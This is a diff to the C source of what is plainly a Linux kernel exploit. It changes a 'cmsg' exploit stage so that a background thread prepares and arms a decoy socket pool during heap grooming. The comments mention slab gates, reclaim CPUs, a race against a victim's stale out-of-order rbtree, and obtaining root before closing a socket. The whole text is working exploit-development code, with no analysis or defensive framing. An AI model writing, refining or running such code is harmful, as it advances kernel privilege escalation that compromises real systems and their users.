@@ -2401,6 +2401,8 @@ static bool full_run_cmsg_stage(struct full_exploit_stage *stage,
 	unsigned int i;
 	unsigned int decoy_early_end = 0;
 	int error_number;
+	struct decoy_bg bg;
+	bool bg_active = false;
 
 	memset(&fclone_pre, 0, sizeof(fclone_pre));
 	memset(&fclone_post, 0, sizeof(fclone_post));
@@ -2408,6 +2410,16 @@ static bool full_run_cmsg_stage(struct full_exploit_stage *stage,
 	memset(&k512_post, 0, sizeof(k512_post));
 	g_slab_gate_verdict = -1;
 	full_init_exploit_stage(stage);
+	/* lhasa100 DECOY_BG: prepare+arm the decoy pool on a background
+	 * thread so the pair build overlaps the guard/flush setup below;
+	 * the pool is adopted (DECOY_BG_KEEP) before the race. */
+	if (decoy_enabled() && decoy_bg_enabled()) {
+		if (decoy_bg_start(&bg, &stage->decoys, filter, q_cpu,
+				   decoy_pick_cpu(old_cpu, morph_cpu, v_cpu,
+						 q_cpu),
+				   port_slot) == 0)
+			bg_active = true;
+	}
 	g_stage_cleanup_cpu = full_pick_cleanup_cpu(old_cpu, morph_cpu,
 						    v_cpu, q_cpu);
 	config.attempts = FULL_GATE_ATTEMPTS_PER_STAGE;
@@ -2460,13 +2472,15 @@ static bool full_run_cmsg_stage(struct full_exploit_stage *stage,
 	error_number = predrain_topup_persistent(predrain, reclaim_cpus,
 						 FULL_RECLAIM_CPU_COUNT);
 	if (error_number != 0) {
+		if (bg_active)
+			decoy_bg_abort(&bg, "predrain_failed");
 		full_cleanup_safe_final_gate_miss(stage, old_cpu, morph_cpu, v_cpu,
 						  q_cpu, false);
 		return false;
 	}
 	/* Acquire the reusable idle decoy pool before the race (never
 	 * between root and close(q_fd)); reused across non-root slots. */
-	if (decoy_enabled()) {
+	if (decoy_enabled() && !bg_active) {
 		char decoy_tag[48];
 
 		snprintf(decoy_tag, sizeof(decoy_tag),
@@ -2508,7 +2522,41 @@ static bool full_run_cmsg_stage(struct full_exploit_stage *stage,
 		 * cannot fire during the ~0.5 s arm and rewrite the victim's stale
 		 * OOO rbtree before close(q_fd).  D/L fclone allocations stay on
 		 * non-q_cpu CPUs before the race has created any stale slot. */
-		if (stage->decoys.count != 0) {
+		if (bg_active) {
+			unsigned int min_ms =
+				decoy_env_cap("DECOY_WAIT_MIN_MS", 0U, 5000U);
+			unsigned int ooo_ms =
+				decoy_env_cap("DECOY_WAIT_OOO_MS", 30000U,
+					     60000U);
+			unsigned int stall_ms =
+				decoy_env_cap("DECOY_WAIT_OOO_STALL_MS", 2000U,
+					     10000U);
+			unsigned int phase2_ms =
+				decoy_env_cap("DECOY_PHASE2_TIMEOUT_MS", 0U,
+					     60000U);
+			int wait_result;
+			unsigned int kept;
+
+			if (phase2_ms != 0U && phase2_ms < ooo_ms)
+				ooo_ms = phase2_ms;
+			wait_result = decoy_bg_wait(&bg, min_ms, ooo_ms,
+						    stall_ms);
+			kept = (wait_result == 1) ?
+			    decoy_bg_keep(&bg, "stage=BC") : 0U;
+			if (kept == 0U || kept != stage->decoys.count) {
+				decoy_bg_abort(&bg, "keep_failed");
+				decoy_discard(&stage->decoys);
+				full_cleanup_safe_final_gate_miss(stage, old_cpu,
+								  morph_cpu, v_cpu,
+								  q_cpu, false);
+				return false;
+			}
+			if (decoy_env_flag("DECOY_VERIFY_PARALLEL"))
+				(void)decoy_verify_parallel(&bg);
+			fprintf(stderr,
+				"DECOY_ARM_L stage=BC slot=%u sent=%u bg=1\n",
+				port_slot, kept);
+		} else if (stage->decoys.count != 0) {
 			unsigned int ds = decoy_arm_l(&stage->decoys, q_cpu);
 
 			fprintf(stderr, "DECOY_ARM_L stage=BC slot=%u sent=%u\n",
